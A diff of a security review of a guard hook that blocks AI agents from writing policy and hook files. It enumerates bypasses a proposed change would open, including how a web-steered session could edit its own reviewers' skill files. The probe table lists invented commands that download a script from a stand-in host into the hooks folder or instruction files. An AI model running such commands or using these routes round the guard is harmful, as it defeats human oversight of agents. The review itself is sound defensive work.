@@ -1,173 +1,176 @@
-# Security Review — docs/write-guard-write-detection
+# Security Review — docs/write-guard-write-detection (confirming pass)
 
-Commit: bc0b1a20
+Commit: aee9f856
 **Scope:** `git diff main...HEAD`: `docs/working/research-2026-12-23-write-guard-write-detection.md` ("the document"), read as the instructions a build would follow
 **Date:** 2026-12-23
-**Based on:** `docs/reviews/code-fact-check-report-2026-12-23-write-guard-write-detection.md`; its known findings are not repeated
+**Based on:** `docs/reviews/code-fact-check-report-2026-12-23-write-guard-write-detection.md`; its known errors are built on, not repeated
 **Threat model:** S1 and H1 of main's `docs/constraints.md`. No hostile author. Web text that steers an honest agent is in scope.
 
-"Old" is the guard on `fix/guard-redirect-no-space`; "narrowed" is the study's patched scratch copy. Probes are invented commands passed to `bash_targets`; none was run in a shell. Counts come from the study's `truth.pkl`.
+"Old" is the guard on `fix/guard-redirect-no-space`. "Narrowed" is the study's scratch copy with the document's search. Probes are invented commands passed to `bash_targets`; none was run in a shell.
 
 ## Trust Boundary Map
 
 ```
-B1: [web text steering an agent] → [Bash call: WRITE_PRIMITIVE, then the hard and soft rules] → [global policy files, instruction files]   (moved: narrower)
-B2: [web text steering an agent] → [Edit/Write call: classify_path, ask when marked]          → [a checkout's skill, command and agent files]   (proposed: candidate 4)
-B3: [a checkout's skill files]   → [owner's merge and release, or a direct reader]             → [instructions an agent follows]
+B1: [web text steering an agent] → [Bash call: write pattern, then hard and soft rules] → [global policy and instruction files]            (moved: narrower)
+B2: [web text steering an agent] → [Edit/Write call: classify_path, ask when marked]    → [a checkout's skill, command and agent files]    (proposed: candidate 4)
+B3: [a checkout's skill files]   → [a direct reader, or merge and release]              → [instructions an agent follows]
 ```
 
 ```
-S1: Bash command text       — request-time    — UNTRUSTED for writes to policy files (an injected agent composes it)
-S2: Edit/Write file path    — request-time    — UNTRUSTED for writes to policy files
-S3: checkout skills/ files  — runtime-mutable — UNTRUSTED as instructions until the owner merges them
-S4: guard patterns          — deploy-time     — trusted (released copy, root owned in the container)
+S1: Bash command text        — request-time    — UNTRUSTED for writes to policy files (a steered agent composes it)
+S2: Edit/Write file path     — request-time    — UNTRUSTED for writes to policy files
+S3: checkout skills/ content — runtime-mutable — UNTRUSTED as instructions until the owner has seen it
+S4: links into a checkout    — runtime-mutable — UNTRUSTED as proof that a file is not live: the guard sees the path it is given, not who links to it
+S5: guard patterns           — deploy-time     — trusted (released copy)
 ```
 
-The guard does not link a write to its target. A misread word can therefore be the only reason a real write is stopped. The narrowing removes those accidental stops at B1. Decision 3 rests on B3 having only one way through.
+The narrowing moves B1 by a small, stated amount. Candidate 4 would remove the check at B2. Whether that is acceptable depends on what stands at B3, and the document says too little about it.
 
 ## Findings
 
-#### 1. The narrowing frees real writes made by the forms the document leaves unseen, so C1 fails even after the newline fix
+#### 1. Candidate 4's condition cannot be checked by the guard, so a build would fail open
 
 **Severity:** Medium
-**Location:** `docs/working/research-2026-12-23-write-guard-write-detection.md:122`, also `:16`, `:97`, `:220`, `:230`
+**Location:** `docs/working/research-2026-12-23-write-guard-write-detection.md:199`, also `:205`, `:283`
+**Boundary:** B2, B3
+**Move:** 5 (invert the access control model)
+**Confidence:** High
+**Legibility-target:** for-author
+
+Evidence:
+> Edit: no ask for a skill path in a checkout, unless it is under `.claude/`, or any `.claude/` folder (the config folder, or a project's own) links to it
+
+The fact-check found that this condition omits the README's `project/skills` links. Adding them to the list does not fix it. The guard receives the path being written. It can resolve that path forward, but it cannot list every link elsewhere that points back at it. It could look in the config folder and the current project, but not in other projects. A build would therefore check the links it can find and pass the rest without asking. A live skill file linked from an unexamined project would then be editable in a marked session. That is against repo constraint H2: input the guard cannot model must be refused, not passed.
+
+**Recommendation:** Replace "pass unless linked" with a condition on location that the guard can verify: pass only inside a linked git worktree under this repository's `.worktrees/`, and keep the ask everywhere else, including main checkouts. The guard already verifies worktree roots from git's own files (`_verified_worktree`), though only under `.claude/`. The README's links point at the main clone, so this leaves them protected. Use the same wording at `:199`, `:205` and `:283`.
+
+#### 2. The owner would be offered candidate 4 without its real cost: a marked session could change the instructions of its own reviewers
+
+**Severity:** Medium
+**Location:** `docs/working/research-2026-12-23-write-guard-write-detection.md:283`, also `:204`
+**Boundary:** B2, B3
+**Move:** 1 (trace the trust boundaries)
+**Confidence:** High on the readers; Medium on how often an edited copy was the one read
+**Legibility-target:** for-author
+
+Evidence:
+> Show the owner that condition with the option. That would end the hold on skill-editing builds in a session that has fetched a page.
+
+The routes from a checkout's skill file to an agent that follows it are:
+
+| Reader | When it takes effect | What stands in between |
+|---|---|---|
+| Review agents told to read and follow a worktree's skill file (126 briefs in 30 days, per the fact-check) | At once, on that branch's own review | Nothing. They run as ordinary agents, without the eval runner's limits |
+| `test/skills/generate-reports.bash` | At the next report run | A temp folder, a tool list per skill, no user settings |
+| Other projects and tools linked to the checkout (`README.md:84`) | At once | Nothing |
+| Installed copies, after merge and release | At the next release | `SKILL.md` needs the owner's merge. A skill's reference files can merge without the owner, so for those the first human look is the release diff |
+
+The first and last rows combine badly. `skills/code-review/references/rubric.md` is a reference file: it helps decide whether a change passes review, and a self-merge may carry it. With candidate 4, a web-steered edit to such a file meets no ask, can shape the review of its own branch, and can merge without the owner. The review reading its own branch's rules is already at odds with H1 today. The ask is what currently stands before it in a marked session, for the Edit and Write route only.
+
+This does not affect the pick, which is to leave the disagreement alone.
+
+**Recommendation:** Give the owner three facts with the option: the location condition from finding 1; that reviewers told to follow a worktree's skill files would follow the edit at once; and that reference files reach a release without a merge question. Suggest an order: first make review briefs name the installed skill files, then relax the ask. Replace "What the ask adds here is small" with a sentence naming the review route.
+
+#### 3. The bypass table leaves out downloads, and says two families are "open, as today" that are in part newly opened
+
+**Severity:** Low
+**Location:** `docs/working/research-2026-12-23-write-guard-write-detection.md:237`, `:243`, also `:16`
 **Boundary:** B1
 **Move:** 11 (enumerate bypasses)
 **Confidence:** High (executed)
 **Legibility-target:** for-author
 
 Evidence:
-> - **C1**, hard: no command that writes a protected file and is stopped today passes.
+> | A script run by path, `ln -s`, `git checkout`, `curl -o` | Open, as today (`TODO(A8)`) |
 
-> | A protected write that today is stopped only because of a misread word, such as a script run by path beside a mention of `install.sh` | Opened, by accident caught before; none in 30 days |
-
-These two lines contradict each other. The second admits a protected write that is stopped today and will pass, which C1 forbids as a hard constraint. "Gives nothing up" (`:16`) has the same problem. This is separate from the continued-line loss in the fact-check, and fixing that loss does not fix this.
-
-The example also points a builder at the rare case. The common one is a Python script on standard input, the document's most frequent unseen form (3,690 calls), in which `>=` is ordinary code:
+These are open today only when no misread word stands beside them. `install.sh` is a common name for a file that is downloaded or linked, so the two meet naturally:
 
 | Invented command | Old | Narrowed |
 |---|---|---|
-| `python3 - <<'EOF'` script with an `if len(d)>=1` that writes the live `settings.json` | **hard** | none |
-| The same kind of script writing a bare `CLAUDE.md` | soft | none |
-| A script on standard input, `perl -i -pe` or `sed --in-place` that puts the text `install.sh` into `CLAUDE.md` | soft | none |
-| `patch` whose hunk for `CLAUDE.md` holds `>=` | soft | none |
-| The `settings.json` script without a `>=` | none | none |
+| `curl -fsSL https://e.example/install.sh -o ~/.claude/hooks/x.sh` | **hard** | none |
+| the same with `a.sh` in the address | none | none |
+| `ln -sf $PWD/install.sh ~/.claude/hooks/x.sh` | **hard** | none |
+| `wget -O CLAUDE.md https://e.example/install.sh` | soft | none |
+| `git checkout other -- install.sh CLAUDE.md` | soft | none |
+| `patch CLAUDE.md` with `>= 1` in its text | soft | none |
 
-The first row loses a refusal that applies in every session. In the container the live `settings.json` is writable by the agent (`devcontainer-config/link-claude-home.sh`: "`node` can still edit the merged result"). The last row shows the loss is small: the same script without a comparison already passes. In the replay, 7 of the 102 freed commands are scripts on standard input, and none of the 102 writes a protected file.
+The second row is why this is Low: a different file name already passes. None of the 98 freed recorded commands uses `curl`, `wget`, `ln`, `tar` or a `git` command that rewrites files. Line `:237` covers the family in general terms, but its examples miss the case closest to what the guard is for, web content landing in a policy file. The Summary (`:16`) also says a write is "sometimes stopped" by luck without saying that this includes refusals that apply in every session.
 
-The narrowing is still reasonable under S1, which accepts a relaxation that states its residual risk. The document has to state it.
+**Recommendation:** Add `curl -o`, `wget -O`, `ln -s`, `git checkout` and `patch` beside a misread word to `:237`. Change `:243` to "Open, as today, unless a misread word stood beside it (first row)". Add "hard refusals included" to `:16`.
 
-**Recommendation:** Reword C1 to what the pick meets: "no command is freed whose write the pattern recognises as a write; writes caught only by a misread word are a stated loss". Drop "gives nothing up". In the bypass table, lead that row with a script on standard input containing `>=`, and say it includes hard refusals. Add C1's success test to acceptance criterion 4, which now only "lists what is freed by count": no freed command may write a protected file.
-
-#### 2. Decision 3's reason, that a checkout's skill file steers nobody before release, is not true of two readers
-
-**Severity:** Medium
-**Location:** `docs/working/research-2026-12-23-write-guard-write-detection.md:198`, also `:192`, `:199`, `:271`
-**Boundary:** B2, B3
-**Move:** 1 (trace the trust boundaries)
-**Confidence:** High on the readers (read, not run); Medium on how often they matter
-**Legibility-target:** for-author
-
-Evidence:
-> so a checkout's `skills/x/SKILL.md` steers nobody until it is merged and released.
-
-- **This repo's own eval runner.** `test/skills/generate-reports.bash` sets `SKILL_FILE` to the checkout's `skills/<skill>/SKILL.md` and passes it as `--system-prompt-file` to a live `claude -p`. A build that edits a skill and regenerates its reports runs that text before any merge. The runner limits the damage: a temp directory, a restricted tool list, `--safe-mode`. "Steers nobody" is still wrong.
-- **Links from a project into a checkout.** The README tells users of other tools to run `ln -s ~/claude-workflows/skills /path/to/project/skills`. For them an edit in that checkout is live at once.
-
-The second reader matters most for candidate 4, which the document offers to the owner. Its exception covers a path under `.claude/` or one "the config folder points to". It does not cover a project whose own `.claude/skills` is a link to its `skills/` folder. There an Edit of `skills/x/SKILL.md` is live in that project, is not spelled under `.claude/`, and is not reached from the config folder. A build following the line as written would drop the ask on a live skill file in a marked session.
-
-Leaving the disagreement alone, the actual pick, is not affected.
-
-**Recommendation:** Say "in this repo, no interactive session loads it before a release; the eval runner does, with restricted tools". For candidate 4 (`:192`, `:271`), widen the exception to any skill folder that a `.claude/` folder links to, the project's own included, or limit the line to this repository. The owner should see that condition before choosing.
-
-#### 3. The watch that would reopen decision 1 has nothing to run it
+#### 4. Criterion 4's safety check depends on a tool that is not kept
 
 **Severity:** Low
-**Location:** `docs/working/research-2026-12-23-write-guard-write-detection.md:272`, also `:34`, `:150`, `:170`
+**Location:** `docs/working/research-2026-12-23-write-guard-write-detection.md:226`-`:227`, also `:34`, `:252`
 **Boundary:** B1
 **Move:** 3 (check the error path)
 **Confidence:** High
 **Legibility-target:** for-author
 
 Evidence:
-> 4. **Watch:** a shell edit of a bare `CLAUDE.md`, `CLAUDE.local.md` or `AGENTS.md` in a marked session. One seen reopens decision 1, with candidate 5 as the start.
+> A replay of recorded commands shows no command newly stopped, counts what is freed, and finds no protected file written by a freed command.
 
 > - The scripts were scratch and are not kept.
 
-Not widening is sound under S1, partly because one bad case would reopen it. The case being watched for is one the guard gives no opinion on, so nothing records it when it happens. Seeing it means replaying transcripts with the write-target reader, and that reader is being discarded. The sample is also thin: "in a marked session" means 6 sessions, so zero cases says little about a rare event. The document concedes the second point at `:151` but not the first.
+The last clause of criterion 4 is the test for C1, a hard constraint. It needs something that works out where a command writes. The study's version spans several scripts that will be gone. A builder who writes a weaker one will find no protected write because the tool cannot see it, and the criterion will pass. The document lists what its own version misses (`:33`), but the criterion does not ask the builder to report the same.
 
-**Recommendation:** Name what performs the watch, or call the decision final on present evidence. A cheap version is a transcript search for a marked session whose shell command holds both a bare instruction-file name and a script on standard input, run when the narrowing's own one-month check is due.
-
-#### 4. The must-stay-stopped cases test only the ask, while the narrowing mostly changes refusals
-
-**Severity:** Low
-**Location:** `docs/working/research-2026-12-23-write-guard-write-detection.md:219`
-**Boundary:** B1
-**Move:** 5 (invert the access control model)
-**Confidence:** High
-**Legibility-target:** for-author
-
-Evidence:
-> `/usr/bin/python3 -c`, `install -m 644 a CLAUDE.md`, `/usr/bin/install a CLAUDE.md`, and `awk 'NR>=2' a >CLAUDE.md` stay stopped.
-
-All three commands written out in full name a bare `CLAUDE.md`, which is the soft rule. Yet 53 of the 56 firing stops removed are hard refusals. The existing suite pins `cp` and `mv` on global files, but a search of it found no `rsync` case, and no interpreter reached through a `node/` folder. That last one is where the `/` lookahead could go wrong: `/home/node/.nvm/versions/node/v20/bin/node -e` must skip two `node/` folders and still match the third `node`. The scratch pattern does this correctly (hard on both guards). No criterion would catch a build that does not.
-
-**Recommendation:** Add must-stay-hard cases on `~/.claude/settings.json` or `~/.claude/hooks/`: `rsync`, `install`, an `awk` with `>=` and a real redirect, and a `node -e` reached through a `node/` folder.
+**Recommendation:** Require three numbers: freed commands, those whose target could not be worked out, and those that run a script by path. Require the last two groups to be read by hand. The freed set is about 98 commands, so reading all of it is a fair alternative that needs no tool.
 
 ## Untested bypass candidates
 
-- **The author's planned one-match-per-line search that keeps the newline.** Not in the reviewed commit. It needs its own check on continued lines.
-- **The same commands through the live hook in Claude Code.** Only `bash_targets` was called. Criterion 6's `Live-verified:` trailer covers this at build time.
+- **The narrowed search in the live hook.** Only `bash_targets` was called here. Criterion 6's `Live-verified:` trailer covers this at build time.
+- **A call when the hook runs out of time.** The document says this was not checked (`:93`). It matters for the old pattern more than for the new one, which removes the known slow cases apart from `SETTINGS_OR_HOOKS`.
 
-Tested, and still stopped by the narrowed copy: `cp` with a brace list, a tab, a continued line, `./` and `--`; `git mv`; `busybox cp`; `xargs cp`; `find -exec cp`; `$(which cp)`; `python3.12 -c` by path; `python3 -c` under a `python/` folder; `node -e` after a `cd` into `/home/node`. On global files, `cp`, `mv`, `install`, `rsync`, inline interpreters by path and an `awk` redirect all stay hard.
+Tested and still hard on the narrowed copy, each naming `~/.claude/settings.json`: `cp` with `./`, `-a`, a tab, quotes, a leading backslash, `command`, and a continued line; `node -e` after `cd /home/node/`; `python3 -u -c`; `env -S 'python3 -c'`; `>` and `>>` with no space.
 
-Tested, and freed: `/home/node/.venv/bin/pytest -c` and `bash /home/node/x.sh -c`, each naming `CLAUDE.md`. Both go from hard to none. Neither is a write in itself, so this is the intended effect.
+Tested and freed: running `./install.sh` with the config folder named. In this repository that is not a way through, because `devcontainer-config/install.sh` refuses to run while an agent session is present, and asks at a terminal. None of the 98 freed commands ran an install script.
 
 ## Answers to the questions asked
 
 | Question | Answer |
 |---|---|
-| Does a narrowing lose a stop an ordinary command needs? | Not where the misread word is the writing command: every such form tried stays stopped. Yes where another unseen form does the writing (finding 1). |
-| Is not widening sound? | Yes under S1: the wider forms are mostly wrong, and other open routes remain. Its reopening condition needs a means (finding 3). |
-| Does decision 3 describe the protection correctly? | Not fully (finding 2, and the fact-check's note on reference files). The pick stands. |
-| Is the bypass table complete enough? | After the continued-line row and finding 1's rewording, yes for the forms tried here. |
-| Does the document leak transcript text? | None found on a full read. It holds counts, generic paths, a repo file name and short flag fragments. It was not compared by machine against the records. |
+| Is the residual risk of the narrowing stated fully and correctly? | C1 is now correct. The Summary and the bypass table are right in substance, with the gaps in finding 3. |
+| Which readers of a checkout's skill file exist? | The four in finding 2. |
+| What condition should go with candidate 4? | A verified worktree under this repository's `.worktrees/` only, never "unless linked", shown together with the review route and the reference-file route (findings 1 and 2). |
+| Would a build made from the acceptance criteria be safe? | Yes for the pattern: the criteria pin the hard rules, the continued line and the slow lines. Criterion 4 needs the change in finding 4. |
+| Does the document leak private transcript text? | None found. Every 40-character stretch of it was compared with the recorded commands. Nine matched, and all are repository paths, spaces or a standard heading line. |
 
 ## Endorsement Claims
 
-- **Claim:** On the 102 recorded commands the narrowing frees, the study's target reader finds no protected file written.
-  **Location:** `docs/working/research-2026-12-23-write-guard-write-detection.md:12`
+- **Claim:** No stretch of 40 or more characters in the document matches a recorded command, apart from repository paths, padding and a heading fragment.
+  **Location:** `docs/working/research-2026-12-23-write-guard-write-detection.md:1-284`
   **Evidence:** executed
-  **Verified:** the replay was re-run through the narrowed copy and gives 102; the fact-check (Claim 3a) found no protected or unresolved target among them.
-  **Not verified:** writes made by a script those commands run by path.
+  **Verified:** all 19,952 distinct single-line windows were compared with the distinct commands in `truth.pkl`; 9 runs matched and each was read.
+  **Not verified:** shorter fragments, and transcript text that is not a shell command, such as prompts and replies.
   **route: code-fact-check**
 
-- **Claim:** The document's text shows no quoted transcript command.
-  **Location:** `docs/working/research-2026-12-23-write-guard-write-detection.md:1-273`
-  **Evidence:** read-static
-  **Verified:** the whole file and the branch's one commit message were read.
-  **Not verified:** a machine comparison of its code spans with the recorded commands.
+- **Claim:** The narrowed copy frees 98 recorded commands, and none of them runs an install script or uses `curl`, `wget`, `ln`, `tar` or a file-changing `git` command.
+  **Location:** `docs/working/research-2026-12-23-write-guard-write-detection.md:66`
+  **Evidence:** executed
+  **Verified:** replay over `truth.pkl` with both guards, then the study's shell reader on each freed command.
+  **Not verified:** what the three freed commands that run a script by path (two shell, one interpreter) go on to write.
+  **route: code-fact-check**
 
 ## Primitive sweep
 
-Primitive sweep: no dangerous primitives in scope. The diff is prose and one pattern sketch, with no exec, fetch, deserialization or path-building call.
+Primitive sweep: no dangerous primitives in scope. The diff is prose and one pattern sketch.
 
 ## Summary Table
 
 | # | Finding | Severity | Boundary | Location | Confidence |
 |---|---------|----------|----------|----------|------------|
-| 1 | Narrowing frees real writes by unseen forms; C1 contradicts the bypass table | Medium | B1 | `:122`, `:230` | High |
-| 2 | Checkout skill files have readers before release; candidate 4's exception misses project links | Medium | B2, B3 | `:198`, `:192` | High / Medium |
-| 3 | The watch that reopens decision 1 has nothing to run it | Low | B1 | `:272` | High |
-| 4 | Must-stay-stopped cases cover only the soft rule | Low | B1 | `:219` | High |
+| 1 | Candidate 4's "unless linked" cannot be checked, so a build fails open | Medium | B2, B3 | `:199`, `:205`, `:283` | High |
+| 2 | The owner is not told that candidate 4 lets a marked session change its own reviewers' instructions | Medium | B2, B3 | `:283`, `:204` | High / Medium |
+| 3 | Bypass table omits downloads and links beside a misread word | Low | B1 | `:237`, `:243`, `:16` | High |
+| 4 | Criterion 4's check needs a tool that is not kept | Low | B1 | `:227` | High |
 
 ## Overall Assessment
 
-The three decisions hold up: do not widen, narrow the three misreadings, leave the skill-file rule for the owner. All four findings can be fixed by editing the document. None needs a different choice. Finding 1 matters most, because a builder is told that nothing stopped today will pass, and that is false for the most common way agents edit files here. No findings beyond these within the code paths read; the endorsement claims are scoped as stated.
+The three picks stand: do not widen, narrow the three misreadings, leave the skill-file disagreement for the owner. The narrowing is a sound relaxation under S1, and its risk is stated apart from wording. The most important thing to fix is what the document says about candidate 4, because the owner would decide on it. Its condition cannot be built as written, and its main cost is missing. All four findings are edits to the document. There are no findings beyond these within the paths read, and the endorsement claims are scoped as stated.
 
 ## Goal-Alignment Note
 
-- **Success criterion:** A markdown report saved to /workspace/.worktrees/wt-2026-12-23-write-guard-write-detection/docs/reviews/security-review-2026-12-23-write-guard-write-detection.md, structured per the security-reviewer skill.
-- **Answered:** all five questions, with probes on both guards and counts from the study's records.
-- **Out of scope:** the guard's current gaps, which names it protects, a hostile author (constraints S1), and the fact-check's known findings.
-- **Escalate:** nothing now. If candidate 4 is offered with Q-515 (whether the guard should go on asking), the owner should see finding 2's condition with it.
+- **Success criterion:** A markdown report with `Commit: aee9f856` at the top, saved to /workspace/.worktrees/wt-2026-12-23-write-guard-write-detection/docs/reviews/security-review-2026-12-23-write-guard-write-detection.md (it replaces the earlier pass's report there), structured per the security-reviewer skill.
+- **Answered:** all four questions, with probes on both guards, a replay of the freed commands and a text comparison for leaks.
+- **Out of scope:** a hostile author (constraints S1), which names the guard protects, gaps already open before this change, and the fact-check's known errors.
+- **Escalate:** review agents that follow a worktree's own skill files let a change shape its own review, which H1 rules out. This exists today and is not caused by this document. It deserves its own roadmap item, ahead of any build of candidate 4.
